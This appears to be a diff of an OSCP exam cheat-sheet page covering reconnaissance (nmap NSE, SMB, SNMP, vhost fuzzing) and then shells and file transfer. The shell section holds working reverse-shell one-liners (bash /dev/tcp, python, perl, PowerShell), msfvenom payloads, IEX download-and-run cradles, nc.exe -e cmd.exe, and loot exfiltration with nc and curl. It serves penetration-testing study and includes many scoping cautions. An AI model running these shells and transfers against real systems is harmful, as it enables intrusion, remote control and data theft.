+rustscan -a $IP -- -sCV                 # fast port discovery piped into nmap -sCV
+
+# Legacy Bash /dev/tcp connect examples below have NO fixed per-port timeout; they can stall.
+# Prefer scanning through an existing route from Kali, or the bounded check below:
+for p in 21 22 25 53 80 88 135 139 389 443 445 1433 3306 3389 5985 8080; do (echo &gt;/dev/tcp/$IP/$p) 2&gt;/dev/null &amp;&amp; echo "$p open"; done
+# wider range, or nc if it exists; otherwise scan through the tunnel from Kali:
+for p in $(seq 1 1024); do (echo &gt;/dev/tcp/$IP/$p) 2&gt;/dev/null &amp;&amp; echo "$p open"; done
+nc -zvn $IP 1-1024 2&gt;&amp;1 | grep -i succeed
+proxychains nmap -sT -Pn -n $IP</code>
+</pre>
+<p class="note"><strong>On this Kali, load an evidence profile and run <code>autorecon-exam --udp "$IP"</code>.</strong> The wrapper uses the reviewed user config/plugins, scans all TCP plus the top 100 UDP ports, and follows up observed SNMP without making the whole AutoRecon run root-owned. Review its printed run directory's <code>_triage.md</code> and <code>_coverage.md</code>. Direct <code>sudo autorecon</code> reads separate root files; re-run Super-AutoRecon&#8217;s <code>./install.sh</code> and verify its output first. <a href="field-autorecon.html#speed-settings">Settings</a> · <a href="field-autorecon.html#local-additions">Details</a>.</p>
+
+</div></details>
+<p class="command-context">Target · Bash · bounded known-service check when GNU timeout is installed</p><pre><button class="copy" type="button">copy</button><code>if command -v timeout &gt;/dev/null 2&gt;&amp;1; then
+  timeout 3 bash -c 'exec 3&lt;&gt;"/dev/tcp/$1/$2"' _ "$IP" 445
+  connect_status=$?
+  printf 'connect exit: %s (124 means timeout)\n' "$connect_status"
+else
+  printf 'No timeout available: use an existing routed native client from Kali.\n'
+fi</code></pre><p class="note">An unsuccessful connect does not distinguish filtering, routing and a closed service. A successful TCP connect is not protocol authentication.</p>
+<details class="block sub operator-card"><summary id="recon-lightweight-triage">Lightweight vulnerability triage</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code># OffSec-named tools; use narrow checks and manually validate every lead
+nmap -Pn -p80,443 --script http-enum,http-headers,http-methods $IP
+nmap -Pn -p445 --script smb2-security-mode,smb2-time,smb2-capabilities $IP
+nikto -h $URL -nointeractive
+
+# Read an NSE script before running it. Do not use exploit, spoofing or DoS
+# behavior merely because a script belongs to a broad category.</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="recon-nse-playbook">NSE script playbook</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code># NSE lives here; read a script before you run it
+ls /usr/share/nmap/scripts/ | grep -F -- "${SERVICE:?Set script-name search term}"    # find scripts for a service
+nmap --script-help "smb-*"                        # purpose, args, and categories of a script/set
+
+# Selection: category, wildcard, or a boolean expression
+nmap -sV --script "default,safe" $IP              # baseline (-sC == --script=default)
+# Script-selection syntax example, NOT a safe allowlist. Expand/review names first.
+# This expression excludes only http-brute; other intrusive scripts may still match.
+nmap -sV --script "http-* and not http-brute" -p80,443 $IP
+# Set NSE_SCRIPT and PORT to the reviewed script name and open port before running.
+nmap -sV --script "${NSE_SCRIPT:?Set reviewed NSE script name}" --script-args key=val,key2=val2 -p "${PORT:?Set target port}" "$IP"
+# Policy gate: Nmap/NSE are named usable; a category is NOT approval of every enabled behavior.
+# Read the exact script. Do not run restricted automatic exploitation, spoofing or other
+# prohibited behavior merely because it belongs to a familiar category.
+
+# HTTP (80/443/8080) — surface, tech, safe checks
+nmap -sV -p80,443,8080 --script "http-enum,http-title,http-headers,http-methods,http-server-header,http-robots.txt,http-git,http-webdav-scan,http-ntlm-info,http-cookie-flags,http-auth" $IP
+
+# SMB (139/445) — os, dialect, shares, users, safe MS17-010 detection
+nmap -sV -p139,445 --script "smb-os-discovery,smb-protocols,smb-security-mode,smb2-security-mode,smb-enum-shares,smb-enum-users,smb-enum-domains,smb-vuln-ms17-010" $IP
+
+# AD host (88/389/445) — domain map with no creds
+nmap -sV -p88,389,445 --script "smb-os-discovery,ldap-rootdse,krb5-enum-users" --script-args krb5-enum-users.realm='dom.local',userdb=users.txt $IP
+
+# Databases
+nmap -sV -p1433 --script "ms-sql-info,ms-sql-ntlm-info,ms-sql-empty-password" $IP
+nmap -sV -p3306 --script "mysql-info,mysql-empty-password,mysql-users,mysql-databases" $IP
+nmap -sV -p1521 --script "oracle-tns-version,oracle-sid-brute" $IP
+nmap -sV -p6379 --script "redis-info" $IP
+nmap -sV -p27017 --script "mongodb-info,mongodb-databases" $IP
+
+# Mail (25 / 110 / 143)
+nmap -sV -p25 --script "smtp-commands,smtp-open-relay,smtp-ntlm-info,smtp-enum-users" $IP
+nmap -sV -p110,143 --script "pop3-capabilities,imap-capabilities,pop3-ntlm-info" $IP
+
+# SNMP (161/udp) — often the fastest win when a community string is set
+sudo nmap -sU -p161 --script "snmp-info,snmp-interfaces,snmp-processes,snmp-netstat,snmp-win32-users,snmp-sysdescr" $IP
+
+# DNS (53) — nsid + zone transfer
+nmap -sV -p53 --script "dns-nsid,dns-zone-transfer" --script-args dns-zone-transfer.domain=dom.local $IP
+
+# FTP / SSH / Telnet
+nmap -sV -p21 --script "ftp-anon,ftp-syst" $IP
+nmap -sV -p22 --script "ssh-auth-methods,ssh2-enum-algos,ssh-hostkey" $IP
+nmap -sV -p23 --script "telnet-encryption,telnet-ntlm-info" $IP
+
+# NFS / RPC / rsync / finger / TFTP
+nmap -sV -p111,2049 --script "rpcinfo,nfs-showmount,nfs-ls,nfs-statfs" $IP
+nmap -sV -p873 --script "rsync-list-modules" $IP
+nmap -sV -p79 --script "finger" $IP
+sudo nmap -sU -p69 --script "tftp-enum" $IP
+
+# RDP / VNC / X11 / IPMI / Java RMI
+nmap -sV -p3389 --script "rdp-ntlm-info,rdp-enum-encryption" $IP
+nmap -sV -p5900 --script "vnc-info,realvnc-auth-bypass,vnc-title" $IP
+nmap -p6000-6005 --script "x11-access" $IP
+sudo nmap -sU -p623 --script "ipmi-version,ipmi-cipher-zero" $IP
+nmap -sV -p1099 --script "rmi-dumpregistry,rmi-vuln-classloader" $IP
+
+# TLS on any port, then a targeted safe vuln sweep (per-service beats a blanket --script vuln)
+nmap -sV -p443 --script "ssl-enum-ciphers,ssl-cert" $IP
+nmap -sV --script "vuln and safe" -p "${PORTS:?Set verified open ports}" "$IP"</code></pre>
+<div class="callout"><strong>Tune, don't blast:</strong> a scoped bundle for the ports you actually found is faster and quieter than <code>-sC</code> everywhere or <code>--script vuln</code> across all ports. Confirm categories with <code>nmap --script-help</code> before trusting an unfamiliar script, and validate every hit by hand — an NSE result is a lead, not proof.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="recon-hostnames-and-vhosts">Hostnames and vhosts</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code>echo "$IP  target.htb www.target.htb" | sudo tee -a /etc/hosts
+ffuf -u http://$IP -H "Host: FUZZ.target.htb" -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -ac
+gobuster vhost -u http://target.htb -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt --append-domain</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="recon-tls-and-headers">TLS and HTTP security headers</summary><div class="operator-card-body">
+<p class="command-context">Kali · Bash · read the certificate, cipher support and response headers</p>
+<pre><button class="copy" type="button">copy</button><code># Certificate + supported protocols/ciphers (offline-capable, no external service)
+sslscan $IP:443
+nmap -sV -p443 --script "ssl-cert,ssl-enum-ciphers" $IP      # weak protocols/ciphers, cert SANs
+# testssl.sh when installed: protocols, cipher order, known TLS CVEs
+testssl.sh --quiet --color 0 https://$IP
+
+# HTTP security headers (what is MISSING is the finding, not what is present)
+curl -skI https://$IP/ | grep -iE 'strict-transport|content-security|x-frame|x-content-type|referrer|permissions-policy'
+# Cert SANs often leak extra vhosts/hostnames -&gt; feed them back into vhost discovery
+openssl s_client -connect $IP:443 -servername $IP &lt;/dev/null 2&gt;/dev/null | openssl x509 -noout -text | grep -A1 'Subject Alternative Name' </code></pre>
+<p class="note">securityheaders.com and SSL Labs are the public graders for an internet-facing scope; on an exam/offline network use the local tools above. A missing HSTS/CSP header is reportable context, not by itself a host compromise. Cert SANs are a cheap source of new hostnames &mdash; cross-check against <a href="tools.html#recon-hostnames-and-vhosts">Hostnames and vhosts</a>.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="recon-content-discovery">Content discovery</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code>feroxbuster -u http://$IP -x php,txt,bak,zip,old -k
+ffuf -u http://$IP/FUZZ -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -e .php,.txt -fc 404
+whatweb http://$IP
+curl -sI http://$IP | grep -iE 'server|x-powered-by'
+
+# Canonical wordlist paths (Kali)
+#   web dirs   /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt  (or common.txt)
+#              /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
+#   vhost/dns  /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+#   users      /usr/share/seclists/Usernames/Names/names.txt  ; .../top-usernames-shortlist.txt
+#   passwords  /usr/share/wordlists/rockyou.txt  ; /usr/share/seclists/Passwords/Common-Credentials/top-passwords-shortlist.txt
+#   custom     cewl -d 2 -m 5 -w custom.txt http://$IP    # then mutate with hashcat rules</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="recon-metadata-and-offline-loot">Metadata and offline loot</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code>exiftool -a -u -g1 downloaded-file
+strings -a -n 6 downloaded-file | less
+pdfinfo document.pdf
+unzip -l document.docx                      # Office files are ZIP containers
+
+# mine author names, usernames, internal paths, software versions and comments
+# locally; only download files that are necessary for the objective</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="recon-smb">SMB</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code>nxc smb "$IP"                                  # banner: OS, domain, signing, SMBv1
+nxc smb "$IP" -u '' -p '' --shares --pass-pol # null session
+nxc smb "$IP" -u guest -p '' --rid-brute
+nxc smb "$IP" -u "$U" -p "$P" --shares READ
+nxc smb "$IP" -u "$U" -p "$P" -M spider_plus     # metadata only by default
+smbclient -N -L //$IP/                      # native fallback</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="recon-snmp">SNMP</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code>onesixtyone -c community.txt $IP     # only a justified list; keep attempts and rate bounded
+snmpwalk -v2c -c public $IP
+snmpbulkwalk -v2c -c $STRING $IP | tee snmp.out
+grep -iE 'swrun|25\.4\.2\.1\.[25]\.' snmp.out   # process names/cmdlines; numeric OIDs when MIBs are not loaded (Kali default)</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="recon-other-services">Other services</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code>ldapsearch -x -H ldap://$IP -b '' -s base namingContexts  # anonymous LDAP base
+# Exam default: native NFS discovery (NetExec NFS automatically probes root escape)
+rpcinfo -p "$IP"
+showmount -e "$IP"
+# HTB / separately reviewed non-exam use; not a read-only export-only check:
+nxc nfs "$IP" --shares
+nxc nfs "$IP" --enum-shares 5
+nxc vnc "$IP"                                        # banner + no-auth check
+openssl s_client -connect $IP:443 # cert CN/SAN often leaks names
+ike-scan -M -A --pskcrack=psk.txt $IP   # UDP 500 aggressive mode</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="recon-port-knocking">Port knocking</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code># a sequence of closed-port hits opens a firewalled port
+for p in 571 290 911; do nmap -Pn --max-retries 0 -p $p $IP; done
+knock $IP 571 290 911 &amp;&amp; ssh user@$IP</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="recon-cloud-aws-s3">Cloud / AWS S3</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code>aws configure                              # paste leaked keys
+aws --endpoint-url http://$IP:PORT s3 ls
+aws --endpoint-url http://$IP:PORT s3 cp s3://bucket/file .</code>
+</pre>
+</div></details>
+</section><section class="block operational-card-section" data-sec="shells and transfer">
+<h2 id="shells-and-transfer">Shells and transfer</h2>
+<div class="callout danger"><strong>OSCP+ proof boundary:</strong> treat a web shell or returned command output as staging only. The current Exam Guide requires proof-file contents to be displayed from their original locations in an interactive shell under the required identity. Establish the interactive session, then re-check identity and IP context.</div>
+<details class="block sub operator-card" open=""><summary id="shells-and-transfer-listeners">Listeners</summary><div class="operator-card-body">
+<p class="note"><strong>Choose one listener for this callback.</strong> The commands below are alternatives. Two listeners cannot bind the same address/port at once; verify the selected listener and reachable callback route before triggering the target. An existing interactive SSH/WinRM session may already meet the objective; a reverse shell is not a prerequisite for further enumeration.</p><pre>
+<button class="copy" type="button">copy</button>
+<code># Kali default: Penelope (auto PTY, F12 menu, modules) — see the next card
+penelope -O -i tun0 -p "$LPORT"
+
+# Kali: use rlwrap for raw Windows cmd.exe / PowerShell reverse shells
+rlwrap nc -lvnp $LPORT
+
+# Generic fallback when line editing/history is not needed
+ncat --listen --verbose $LPORT</code>
+</pre>
+</div></details>
+<details class="block sub operator-card" open=""><summary id="shells-and-transfer-penelope">Penelope (OSCP mode)</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code>sudo apt install penelope
+penelope -h | grep -c -- '--upload-dir'   # 0 = v0.21.0-tag behavior (menu cd is LOCAL)
+penelope -cu                               # pre-exam: check every module download URL
+
+# Preferred handler; bind only to the exam VPN interface
+penelope -O -i tun0 -p "$LPORT"
+
+# Keep the minimal fallback available
+rlwrap nc -lvnp $LPORT</code></pre>
+<p class="command-context">Penelope menu · F12 (PTY) or Ctrl-D (readline) · stand in a writable directory in the shell first</p>
+<pre><button class="copy" type="button">copy</button><code>modules
+run lse                                          # Linux: in memory, background
+run peass_ng                                     # Linux: LinPEAS in memory, background
+run upload_privesc_scripts pspy                  # Linux: arch-matched pspy
+run upload_privesc_scripts winpeas privesccheck  # Windows
+run upload_potato GodPotato                      # Windows: case-sensitive name
+run upload_local_exploits dirtypipe              # Linux: PoC source, compile yourself
+run cleanup                                      # remove what this session uploaded
+interact                                         # back to the shell</code></pre>
+<div class="callout warn"><strong>Feature boundary:</strong> <code>-O</code>/<code>--oscp-safe</code> is an upstream safety mode, not OffSec approval. It disables exactly <code>meterpreter</code>, <code>traitor</code> and <code>ngrok</code>. <code>panix</code> (persistence) stays enabled, so leave it off. Never connect <code>--mcp</code> (newer builds) to an AI/LLM client. Background script output and session logs live under <code>~/.penelope/sessions/</code> and can contain credentials. Full guide: <a href="penelope.html">Penelope modules</a>.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="shells-and-transfer-reverse-shells">Reverse shells</summary><div class="operator-card-body">
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled">
+
+<code># Linux
+bash -c 'bash -i &gt;&amp; /dev/tcp/LHOST/LPORT 0&gt;&amp;1'
+python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("LHOST",LPORT));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/bash")'
+mkfifo /tmp/f; nc LHOST LPORT &lt; /tmp/f | /bin/sh &gt; /tmp/f 2&gt;&amp;1; rm /tmp/f
+php -r '$s=fsockopen("LHOST",LPORT);exec("/bin/sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");'   # only if fsockopen actually occupies descriptor 3; verify or use a reviewed PHP implementation
+perl -e 'use Socket;$i="LHOST";$p=LPORT;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,"&gt;&amp;S");open(STDOUT,"&gt;&amp;S");open(STDERR,"&gt;&amp;S");exec("/bin/sh -i");'
+
+# Kali listener for the raw Windows shell (start before triggering it)
+rlwrap nc -lvnp $LPORT
+
+# Target PowerShell prompt: paste this script directly; no expanding child -Command wrapper.
+$c=New-Object Net.Sockets.TCPClient('LHOST',LPORT);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2&gt;&amp;1|Out-String);$sb=[Text.Encoding]::ASCII.GetBytes($r+'PS '+(pwd).Path+'&gt; ');$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()
+
+# Base64 changes representation, not execution rights or AV/AMSI behavior.
+# Diagnose the failing stage before choosing another representation or an msfvenom
+# shell_reverse_tcp binary (msfvenom is allowed on all targets), or a different language.
+# Do not spend your one Metasploit target just to land a shell a manual payload can give.
+# Base64 (UTF-16LE) variant — survives an injection sink that mangles quotes/spaces.
+# Build on Kali:  echo -n "$PS_ONELINER" | iconv -t UTF-16LE | base64 -w0
+powershell -e &lt;BASE64&gt;</code>
+</pre>
+<details class="test-drawer command-guide"><summary id="device-guide-reverse-shell-choice">Choose the shell and isolate callback failures</summary><div class="details-body"><div class="guide-grid">
+<div class="guide-step"><strong>Match the context</strong><p>Confirm OS, architecture, available interpreter, shell syntax, quoting layers, working directory, and process lifetime before choosing a launcher.</p></div>
+<div class="guide-step"><strong>Prove egress first</strong><p>Test the literal Kali address and intended port from the same process context. Variables exported on Kali do not exist on the target.</p></div>
+<div class="guide-step"><strong>Match the handler</strong><p>Raw <code>shell_reverse_tcp</code> and one-liners use Netcat/Ncat or Penelope; staged Meterpreter payloads need their matching handler and remain subject to the one-target limit.</p></div>
+<div class="guide-step"><strong>Failure order</strong><p>Re-check command execution → quoting/encoding → route → listener interface/port → architecture/runtime → endpoint controls. Do not rotate payloads before locating the failed layer.</p></div>
+</div></div></details>
+</div></details>
+<details class="block sub operator-card"><summary id="shells-and-transfer-bind-shells">Bind-shell fallback</summary><div class="operator-card-body">
+<div class="callout warn"><strong>Use only after proving the route:</strong> a bind shell helps when the target cannot call Kali but Kali can reach a target port. It does not bypass NAT, a missing pivot route, or an inbound firewall. It also exposes a listening service, so choose a scoped high port, stop it promptly, and remove transferred payloads.</div>
+<pre><button class="copy" type="button">copy</button><code># Target Linux — only when this Ncat build supports -e
+ncat -lvnp BINDPORT -e /bin/bash
+
+# Kali connects to the target listener
+ncat TARGET BINDPORT
+
+# Build architecture-matched standalone payloads on Kali
+msfvenom -p linux/x64/shell_bind_tcp LPORT=BINDPORT -f elf -o bind.elf
+msfvenom -p windows/x64/shell_bind_tcp LPORT=BINDPORT -f exe -o bind.exe
+
+# Raw Windows CMD/PowerShell shell: always wrap the Kali connector with rlwrap
+rlwrap -cAr ncat TARGET BINDPORT</code></pre>
+<p class="note">Confirm target ownership, architecture, reachability, and the exact handler before execution. Penelope is a reverse-shell handler, not a bind-shell connector. A routed pivot may require a forward before Kali can reach the listening target port.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="shells-and-transfer-stabilize">Stabilize</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code># Caught with penelope? It already has a full PTY - skip this. nc fallback:
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+# Ctrl-Z, then on Kali:
+stty raw -echo; fg
+export TERM=xterm; stty rows 50 cols 200
+# no python?
+script -qc /bin/bash /dev/null</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="shells-and-transfer-windows-interactive">Windows: fully interactive shell (ConPtyShell) and nc.exe</summary><div class="operator-card-body">
+<p class="note">A plain <code>cmd</code>/PowerShell reverse shell has no TTY: Ctrl-C kills it, arrow keys and tab completion do nothing, and interactive programs hang. On Windows 10 1809 / Server 2019 and later, ConPtyShell gives a real console. Older builds: keep <code>rlwrap</code> on the listener.</p>
+<p class="command-context">Kali and target Windows · each comment names the side</p>
+<pre><button class="copy" type="button">copy</button><code># Kali: listener that hands your terminal size to the target (same terminal you will use)
+stty raw -echo; (stty size; cat) | nc -lvnp $LPORT
+# Kali: serve the script (github.com/antonioCoco/ConPtyShell, fetched before the exam)
+sudo python3 -m http.server 80
+
+# Target PowerShell
+IEX(IWR http://$LHOST/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell $LHOST $LPORT
+# Exit cleanly, then run `reset` on Kali to restore your terminal
+
+# nc.exe: Kali ships a 32-bit Windows build, handy for FullPowers, services and DLL payloads
+ls /usr/share/windows-resources/binaries/nc.exe
+nc.exe -e cmd.exe $LHOST $LPORT         # on target, after transfer</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="shells-and-transfer-powercat">powercat (PowerShell nc)</summary><div class="operator-card-body">
+<p class="command-context">Target · PowerShell · when nc.exe cannot be dropped but PowerShell runs</p>
+<pre><button class="copy" type="button">copy</button><code># Load it in memory, then use it like netcat
+. .\powercat.ps1                       # or: IEX(New-Object Net.WebClient).DownloadString('http://LHOST/powercat.ps1')
+powercat -c LHOST -p LPORT -e cmd.exe  # reverse shell
+powercat -l -p LPORT -e cmd.exe        # bind shell
+powercat -c LHOST -p LPORT -i input    # file transfer (send)
+powercat -l -p LPORT -of out.file      # file transfer (receive)
+# One-liner payload to copy-paste or stage:
+powercat -c LHOST -p LPORT -e cmd.exe -g</code></pre>
+<p class="note">Script-content inspection (AMSI) may block it on a hardened host; if the load is blocked, that is a detection-layer signal, not a syntax error. See the <a href="tools.html#exploit-adaptation-av">AV-aware delivery</a> card.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="shells-and-transfer-payload-generation">Payload generation</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code># Kali listener for either raw Windows shell_reverse_tcp payload below
+rlwrap nc -lvnp $LPORT
+
+# msfvenom is permitted on all targets; Metasploit/Meterpreter limits still apply
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o s.exe
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f elf -o s
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f raw -o sc.bin</code>
+</pre>
+<details class="test-drawer command-guide"><summary id="device-guide-payload-handler">Payload and handler pairing</summary><div class="details-body"><div class="guide-grid">
+<div class="guide-step"><strong>Architecture</strong><p>Confirm target OS and x86/x64 before generation. A transferred file and a successfully started process are separate facts.</p></div>
+<div class="guide-step"><strong>Payload family</strong><p>Use a raw shell when a simple handler is enough. Meterpreter has a different handler and the exam’s one-selected-target constraint.</p></div>
+<div class="guide-step"><strong>Transport</strong><p>Set <code>LHOST</code> to the address the target can route to, not automatically Kali’s first interface. Start the listener before execution.</p></div>
+<div class="guide-step"><strong>Integrity</strong><p>Hash the generated and transferred files. If execution fails, distinguish transfer corruption, architecture, loader/runtime, static detection, process behavior, and network behavior.</p></div>
+</div></div></details>
+</div></details>
+<details class="block sub operator-card"><summary id="shells-and-transfer-file-transfer">File transfer</summary><div class="operator-card-body">
+<p class="command-context">Mixed reference · choose only the lines for the stated host and interpreter</p><pre><button class="copy" type="button">copy</button><code># Penelope session (menu): no server needed; files land in the shell's cwd
+upload $TOOLS/f
+download /path/loot.zip
+
+# Kali side
+sudo python3 -m http.server 80
+sudo impacket-smbserver share . -smb2support -username t -password t    # modern Windows blocks guest SMB2; authenticate: net use \\$LHOST\share /user:t t
+
+# Linux target
+curl http://$LHOST/f -o f ; wget http://$LHOST/f
+
+# Windows target
+iwr -UseBasicParsing -Uri "http://${LHOST}/f" -OutFile f
+copy \\$LHOST\share\f .
+
+# outbound copy, with an integrity check
+nc -lvnp 443 &gt; out.zip      # Kali
+cat out.zip | nc $LHOST 443 # target
+sha256sum out.zip           # Linux
+Get-FileHash out.zip -Algorithm SHA256   # Windows PowerShell</code></pre>
+<div class="callout good"><strong>Need another direction or OS?</strong> Open the dedicated <a href="transfers.html">File Movement page</a> for a situation picker, authenticated NetExec/SMB/SSH paths, Windows and Linux upload recipes, constrained shells, host-to-host movement, integrity checks, and failure routing.</div>
+<details class="test-drawer command-guide"><summary id="device-guide-transfer-choice">Choose a transfer route without guessing</summary><div class="details-body"><div class="guide-grid">
+<div class="guide-step"><strong>Direction</strong><p>Decide whether Kali serves, Kali receives, the target pulls, the target pushes, or two compromised hosts exchange the file.</p></div>
+<div class="guide-step"><strong>Reachability</strong><p>Use the address and port reachable from that host or pivot context. Bind receivers narrowly and avoid exposing loot directories.</p></div>
+<div class="guide-step"><strong>Available client</strong><p>Choose a native tool already present—curl, wget, PowerShell, SMB, SCP, or NetExec—before adding another binary.</p></div>
+<div class="guide-step"><strong>Verify and clean</strong><p>Compare hashes, preserve filenames and executable bits when needed, stop temporary servers, and remove only your staged files.</p></div>
+</div></div></details>
+</div></details>
+<details class="block sub operator-card"><summary id="shells-and-transfer-writable-directories">Writable-directory checks</summary><div class="operator-card-body">
+<div class="callout good"><strong>These prove file creation and cleanup.</strong> They do not merely inspect permission bits. A writable directory can still be mounted <code>noexec</code> or governed by AppLocker, WDAC, SELinux, AppArmor, or endpoint protection.</div>
+<pre><button class="copy" type="button">copy</button><code># Linux / Unix — common staging paths; creates a unique empty file, then removes it
+for d in "$PWD" /tmp /var/tmp /dev/shm "${HOME:-}" /opt /srv /var/www /var/www/html; do [ -d "$d" ] || continue; if f=$(mktemp "$d/.write-test.XXXXXX" 2&gt;/dev/null); then if rm -- "$f"; then printf '[+] create/delete: %s\n' "$d"; else printf '[!] created; cleanup failed: %s\n' "$f"; fi; else printf '[-] create blocked: %s\n' "$d"; fi; done</code></pre>
+<pre><button class="copy" type="button">copy</button><code># Windows PowerShell — current path, user temp, system temp, public and web roots
+@((Get-Location).Path,$env:TEMP,$env:TMP,'C:\Windows\Temp','C:\Users\Public','C:\ProgramData','C:\inetpub\wwwroot') | Where-Object { $_ -and (Test-Path -LiteralPath $_ -PathType Container) } | Sort-Object -Unique | ForEach-Object { $d=$_; $f=Join-Path $d ('.write-test-{0}.tmp' -f [guid]::NewGuid()); $made=$false; try { $s=[IO.File]::Open($f,[IO.FileMode]::CreateNew,[IO.FileAccess]::Write,[IO.FileShare]::None); $made=$true; $s.Dispose(); Remove-Item -LiteralPath $f -Force -ErrorAction Stop; "[+] create/delete: $d" } catch { if ($made) { "[!] created; cleanup failed: $f" } else { "[-] create blocked: $d" } } }</code></pre>
+<details class="deep-dive"><summary id="nav-cmd-fallback">CMD fallback</summary><div class="details-body">
+<pre><button class="copy" type="button">copy</button><code>REM Interactive CMD. In a .bat file, change %D to %%D.
+REM First open a CMD prompt with delayed expansion, then run the next line there:
+cmd /d /v:on
+for %D in ("%CD%" "%TEMP%" "C:\Windows\Temp" "C:\Users\Public" "C:\ProgramData" "C:\inetpub\wwwroot") do @if exist "%~D\" (set "WT=.write-test-!RANDOM!-!RANDOM!.tmp" &amp; if not exist "%~D\!WT!" (2&gt;nul (copy /y nul "%~D\!WT!" &gt;nul) &amp;&amp; (del /q "%~D\!WT!" &amp; if exist "%~D\!WT!" (echo [!] cleanup failed: %~D\!WT!) else (echo [+] create/delete: %~D)) || echo [-] create blocked: %~D))
+REM Use %%D instead of %D in a batch file. Type exit to leave this CMD prompt.</code></pre>
+</div></details>
+<div class="recheck-strip"><strong>Execution check:</strong> on Linux follow with <code>findmnt -T PATH -o TARGET,OPTIONS</code>; on Windows inspect <code>Get-AppLockerPolicy -Effective</code> only when permitted and available. Write access, execution policy, architecture, and endpoint controls are separate questions.</div>
+<details class="test-drawer command-guide"><summary id="device-guide-write-versus-execute">What a successful write check does—and does not—prove</summary><div class="details-body"><div class="guide-grid">
+<div class="guide-step"><strong>Proven</strong><p>The current identity created and removed a new file in that directory at that moment.</p></div>
+<div class="guide-step"><strong>Not proven</strong><p>Overwrite rights, rename rights, script execution, binary execution, a privileged consumer, or a reliable trigger.</p></div>
+<div class="guide-step"><strong>Linux next check</strong><p>Inspect mount options, ACLs, SELinux/AppArmor context, owner/group, interpreter availability, and the exact process that would consume the file.</p></div>
+<div class="guide-step"><strong>Windows next check</strong><p>Inspect ACLs, AppLocker/WDAC where visible, architecture, endpoint controls, service/task identity, and whether you can replace the exact dependency.</p></div>
+</div></div></details>
+</div></details>
+<details class="block sub operator-card"><summary id="shells-and-transfer-upload-receiver">Upload receiver</summary><div class="operator-card-body">
+<p class="command-context">Kali · Bash · one-time preparation</p><pre><button class="copy" type="button">copy</button><code># Prepare once before the exam; require uploadserver 6.0.3 or newer
+uv tool install 'uploadserver&gt;=6.0.3'</code></pre><p class="command-context">Kali · Bash · receiver terminal; set LHOST to the target-reachable VPN address</p><pre><button class="copy" type="button">copy</button><code>read -r -s -p 'Temporary upload password: ' UPLOAD_PASS; printf '\n'
+mkdir -p /tmp/oscp-upload &amp;&amp; cd /tmp/oscp-upload
+uvx --from uploadserver uploadserver --bind "$LHOST" --basic-auth-upload "transfer:$UPLOAD_PASS" 8000</code></pre><p class="command-context">Linux target · Bash · separate terminal; enter the same transfer password</p><pre><button class="copy" type="button">copy</button><code>read -r -s -p 'Temporary upload password: ' UPLOAD_PASS; printf '\n'
+curl -fS --user "transfer:$UPLOAD_PASS" -F 'files=@loot.zip' "http://${LHOST}:8000/upload"</code></pre><p class="note">Plain HTTP exposes the temporary Basic credentials in transit. Bind to the reachable VPN address, use an isolated folder, stop the receiver afterward, and compare file hashes. <a href="transfers.html#nav-authenticated-upload-receiver">Complete transfer choices</a>.</p>
+<details class="test-drawer command-guide"><summary id="device-guide-upload-receiver">Receiver safety and troubleshooting</summary><div class="details-body"><div class="guide-grid">
+<div class="guide-step"><strong>Before</strong><p>Create an empty temporary directory, bind only to the reachable lab/VPN address, choose a temporary unique password, and confirm the expected source host.</p></div>
